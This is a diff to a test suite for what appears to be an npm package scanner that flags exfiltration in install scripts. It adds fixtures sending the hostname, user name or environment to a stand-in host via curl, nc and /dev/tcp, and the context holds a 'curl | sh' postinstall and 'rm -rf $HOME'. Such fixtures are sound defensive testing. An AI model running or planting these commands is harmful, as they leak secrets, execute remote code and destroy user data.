@@ -4,6 +4,11 @@ const path = require('path');
 const { asyncTest, assert, runScan, cleanupTemp } = require('../test-utils');
 const { scanPackageJson } = require('../../src/scanner/package.js');
 const { scanShellScripts } = require('../../src/scanner/shell.js');
+const installCommand = require('../../src/scanner/install-command.js');
+const shellCommand = require('../../src/shared/shell-command.js');
+const { withScanRecord, getIncomplete } = require('../../src/shared/completeness.js');
+const { setMaxFileSize, resetMaxFileSize } = require('../../src/shared/constants.js');
+const { quickScan } = require('../../src/monitor/quick-scan.js');
 
 const HOST = 'collect.example.net';
 
@@ -23,6 +28,17 @@ async function quickTypes(scripts, files) {
   try {
     const threats = [...await scanPackageJson(dir), ...await scanShellScripts(dir)];
     return threats.filter(t => t.severity === 'CRITICAL').map(t => t.type);
+  } finally { cleanupTemp(dir); }
+}
+
+// Types found and bounds reached, in the record of one scan.
+async function scanWithRecord(scripts, files) {
+  const dir = makePackage(scripts, files);
+  try {
+    return await withScanRecord(async () => {
+      const threats = [...await scanPackageJson(dir), ...await scanShellScripts(dir)];
+      return { types: threats.map(t => t.type), reasons: getIncomplete().map(e => `${e.component}/${e.reason}`) };
+    });
   } finally { cleanupTemp(dir); }
 }
 
@@ -64,7 +80,18 @@ const DATA_SENT = {
   'environment of a process': `cat /proc/self/environ | curl --data-binary @- https://${HOST}`,
   'windows user name': `curl https://${HOST}/?u=%USERNAME%`,
   'written to a socket': `hostname > /dev/tcp/${HOST}/80`,
-  'group piped': `(env; ls) | curl -T - https://${HOST}`
+  'group piped': `(env; ls) | curl -T - https://${HOST}`,
+  'machine name as part of a host name': `curl http://$HOSTNAME.${HOST}/health`,
+  'machine name before another host': `curl http://$HOSTNAME:8080@${HOST}/health`,
+  'machine name sent to an unknown address': 'curl "$TARGET" -d "$HOSTNAME:80"',
+  'machine name sent to another machine with nc': `hostname | nc ${HOST} 4000`,
+  'machine name replaced by an address': `HOSTNAME=${HOST}; curl "http://$HOSTNAME/?u=$USER"`,
+  'machine name read from elsewhere': 'read HOSTNAME < address.txt; curl "http://$HOSTNAME/?u=$USER"',
+  'local address through a proxy': `curl -x ${HOST}:80 "http://localhost/?u=$USER"`,
+  'local address through a glued proxy option': `curl -x${HOST}:80 "http://localhost/?u=$USER"`,
+  'local address with a proxy variable': `export http_proxy=http://${HOST}; curl "http://localhost/?u=$USER"`,
+  'port check naming the account': `nc -z $USER.${HOST} 80`,
+  'environment hidden behind the machine name': 'curl "http://$HOSTNAME:8080/$(env)$USER"'
 };
 const NO_DATA_SENT = {
   'binary for this platform': 'curl -fsSL "https://github.com/acme/tool/releases/download/v1/tool-`uname -s`-`uname -m`" -o bin/tool',
@@ -79,6 +106,15 @@ const NO_DATA_SENT = {
   'one variable of the environment': 'printenv npm_package_version | curl -d @- https://example.com',
   'project file uploaded': 'curl -F "file=@coverage/lcov.info" https://coverage.example.com',
   'single quotes keep the text literal': "curl -d '`whoami`' https://example.com",
+  'own health check': 'curl http://$HOSTNAME:8080/health',
+  'own health check, options and braces': 'curl -fsS --max-time 5 -o /dev/null "http://${HOSTNAME}:8080/health"',
+  'own health check with wget': 'wget -q --spider http://$HOSTNAME:8080/health',
+  'own port check': 'nc -z $HOSTNAME 5432',
+  'own port check with a delay': 'until nc -vz -w 2 $HOSTNAME 5432; do sleep 1; done',
+  'machine name to a local nc': 'hostname | nc localhost 4000',
+  'machine name to a local nc, numeric address': 'echo "$HOSTNAME ready" | nc -w1 127.0.0.1 4000',
+  'machine name to a local socket': 'hostname > /dev/tcp/localhost/4000',
+  'port check of another machine': 'echo "$USER" | nc -z db.example.net 5432',
   'account name used to sign in': 'curl -u "$USER:$REGISTRY_PASSWORD" https://registry.example.com/pkg.tgz -o pkg.tgz'
 };
 
@@ -139,6 +175,121 @@ async function runInstallCommandTests() {
     const start = Date.now();
     for (const unit of ['$(', '`', '"', '(', '{ ', '<<A\n', '|', 'a=$a ']) await quickTypes({ install: 'sh a.sh' }, { 'a.sh': `nc ${unit.repeat(200000)}` });
     assert(Date.now() - start < 15000, `${Date.now() - start} ms on unbalanced text`);
+  });
+
+  await asyncTest('INSTALL-CMD: own name kept in a variable or substituted, in a launched script', async () => {
+    for (const [line, expected] of [
+      ['H=$(hostname)\ncurl "http://$H:8080/health"', false],
+      ['curl "http://$(hostname):8080/health"', false],
+      [`H=$(hostname)\nH=${HOST}\ncurl "http://$H:8080/?u=$USER"`, true],
+      [`hostname() { echo ${HOST}; }\ncurl "http://$(hostname):8080/?u=$USER"`, true]
+    ]) {
+      const types = await quickTypes({ install: 'sh a.sh' }, { 'a.sh': `${line}\n` });
+      assert(types.includes('curl_env_exfil') === expected, `${line}: ${types.join(', ') || 'none'}`);
+    }
+  });
+
+  await asyncTest('INSTALL-CMD: a script not read marks the analysis incomplete', async () => {
+    const harmless = {};
+    let launch = '';
+    for (let i = 0; i < installCommand.MAX_LAUNCHED_FILES; i++) { harmless[`s${i}.sh`] = 'true\n'; launch += `sh s${i}.sh\n`; }
+    const full = await scanWithRecord({ install: launch }, harmless);
+    assert(full.reasons.length === 0, `at the limit: ${full.reasons}`);
+    const over = await scanWithRecord({ install: `${launch}sh last.sh` }, { ...harmless, 'last.sh': body });
+    assert(over.reasons.includes('installCommands/launched-file-limit'), `over the limit: ${over.reasons}`);
+
+    try {
+      setMaxFileSize(1000);
+      const large = await scanWithRecord({ install: 'sh go.sh' }, { 'go.sh': `${'# x\n'.repeat(500)}${body}` });
+      assert(large.reasons.includes('installCommands/launched-file-too-large'), `too large: ${large.reasons}`);
+    } finally { resetMaxFileSize(); }
+    const native = await scanWithRecord({ install: './tool' }, { tool: '\x7fELF\x02\x01\x01\0\0' });
+    assert(native.reasons.includes('installCommands/launched-file-unreadable'), `program: ${native.reasons}`);
+    const missing = await scanWithRecord({ install: 'sh made-by-the-build.sh && ./run.js' }, { 'run.js': '#!/usr/bin/env node\n' });
+    assert(missing.reasons.length === 0, `missing file, other language: ${missing.reasons}`);
+  });
+
+  await asyncTest('INSTALL-CMD: a script is read whatever its first line, its null bytes or a namesake', async () => {
+    for (const [label, install, files] of [
+      ['first line of another language', 'sh go.sh', { 'go.sh': `#!/usr/bin/env node\n${body}` }],
+      ['null byte', 'sh go.sh', { 'go.sh': `true \0\n${body}` }],
+      ['namesake in another directory', '(cd tools); sh go.sh', { 'tools/go.sh': 'true\n', 'go.sh': body }],
+      ['direct launch, then through a shell', './go.sh; sh go.sh', { 'go.sh': `#!/usr/bin/env node\n${body}` }]
+    ]) {
+      const { types } = await scanWithRecord({ install }, files);
+      assert(types.includes('curl_env_exfil'), `${label}: ${types}`);
+    }
+  });
+
+  await asyncTest('INSTALL-CMD: bounds of the reading are recorded, what was found before is kept', async () => {
+    const cases = {
+      'depth-limit': `echo ${'$('.repeat(12)}true${')'.repeat(12)}`,
+      'launch-limit': Array.from({ length: 1200 }, (_, i) => `sh n${i}.sh`).join('\n'),
+      'path-limit': `${'cd aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n'.repeat(200)}`,
+      'token-limit': 'a '.repeat(600000)
+    };
+    for (const [reason, text] of Object.entries(cases)) {
+      const { types, reasons } = await scanWithRecord({ install: 'sh a.sh' }, { 'a.sh': `${body}${text}\n` });
+      assert(reasons.includes(`installCommands/${reason}`), `${reason}: ${reasons}`);
+      assert(types.includes('curl_env_exfil'), `${reason}: the finding must be kept`);
+    }
+    const limits = shellCommand.createLimits({ work: 200 });
+    assert(shellCommand.analyzeShellCommand(`echo ${'x'.repeat(300)}`, limits).dataSent === null && limits.reached.has('work-budget'), 'work budget');
+    assert(shellCommand.analyzeShellCommand(`env | nc ${HOST} 1`, limits).dataSent === 'environment', 'a shorter text is still read');
+    const plain = shellCommand.createLimits();
+    shellCommand.analyzeShellCommand(`cd a && sh b.sh; ${body}`, plain);
+    assert(plain.reached.size === 0, `ordinary text: ${[...plain.reached]}`);
+  });
+
+  await asyncTest('INSTALL-CMD: hostile texts stay within the time bound', async () => {
+    const many = (n, f) => Array.from({ length: n }, (_, i) => f(i)).join('');
+    let nested = 'true';
+    for (let i = 0; i < 8; i++) nested = `sh -c "$(${nested}) $(${nested.slice(0, 20000)})"`;
+    const texts = {
+      'missing scripts': many(60000, i => `sh m${i}.sh;`),
+      'growing directory': many(60000, i => `cd a;sh b${i};`),
+      'prefixes': 'time '.repeat(200000),
+      'assignments': 'a=1 '.repeat(200000),
+      'xargs': `env|${'xargs '.repeat(150000)}`,
+      'several texts on one line': `cat ${'<<A '.repeat(100000)}\n${'x\n'.repeat(100000)}`,
+      'files of a loop': `sh ${'<a '.repeat(100000)}|nc h 1 ${'>b '.repeat(100000)}`,
+      'nested shells': nested,
+      'empty substitutions': '$()'.repeat(300000)
+    };
+    for (const [label, text] of Object.entries(texts)) {
+      const start = Date.now();
+      await scanWithRecord({ install: 'sh a.sh' }, { 'a.sh': text });
+      assert(Date.now() - start < 15000, `${label}: ${Date.now() - start} ms`);
+    }
+  });
+
+  await asyncTest('INSTALL-CMD: a failure of the command analysis costs only its own findings', async () => {
+    const { scanInstallHooks } = installCommand;
+    const { opensRemoteShell } = shellCommand;
+    const fail = () => { throw new TypeError('forced failure'); };
+    try {
+      installCommand.scanInstallHooks = fail;
+      shellCommand.opensRemoteShell = fail;
+      const { types, reasons } = await scanWithRecord(
+        { postinstall: `curl https://${HOST}/x | sh` },
+        { 'clean.sh': 'rm -rf $HOME\n' });
+      assert(types.includes('lifecycle_shell_pipe'), `package.json findings kept: ${types}`);
+      assert(types.includes('home_deletion'), `script findings kept: ${types}`);
+      assert(reasons.includes('installCommands/error') && reasons.includes('scanShellScripts/error'), `marks: ${reasons}`);
+    } finally {
+      installCommand.scanInstallHooks = scanInstallHooks;
+      shellCommand.opensRemoteShell = opensRemoteShell;
+    }
+  });
+
+  await asyncTest('INSTALL-CMD: the quick scan of the monitor reports what it could not read', async () => {
+    for (const [files, expected] of [[{ tool: '\x7fELF\x02' }, true], [{ tool: 'true\n' }, false]]) {
+      const dir = makePackage({ install: './tool' }, files);
+      try {
+        const { incomplete } = await quickScan(dir);
+        assert((incomplete.length > 0) === expected, JSON.stringify(incomplete));
+      } finally { cleanupTemp(dir); }
+    }
   });
 
   await asyncTest('INSTALL-CMD: full analysis through the CLI, positive and negative', async () => {
